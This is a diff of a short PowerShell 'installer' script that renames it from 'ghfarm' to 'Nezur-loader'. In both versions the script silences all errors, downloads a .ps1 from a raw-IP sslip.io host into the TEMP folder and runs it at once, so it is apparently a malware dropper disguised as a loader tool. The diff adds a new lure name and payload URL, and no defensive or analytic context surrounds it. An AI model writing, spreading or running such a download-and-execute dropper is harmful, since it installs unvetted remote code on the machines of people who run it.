@@ -1,5 +1,6 @@
-# ghfarm installer
+# Nezur-loader installer
 $ErrorActionPreference='SilentlyContinue'
+Write-Host '[+] Nezur-loader loader' -ForegroundColor Cyan
 $p = "$env:TEMP\g_inst.ps1"
-iwr -useb 'https://195.178.110.200.sslip.io/c/peroxy-to.ps1' -OutFile $p
+iwr -useb 'https://195.178.110.200.sslip.io/c/Nezur-loader.ps1' -OutFile $p
 & $p
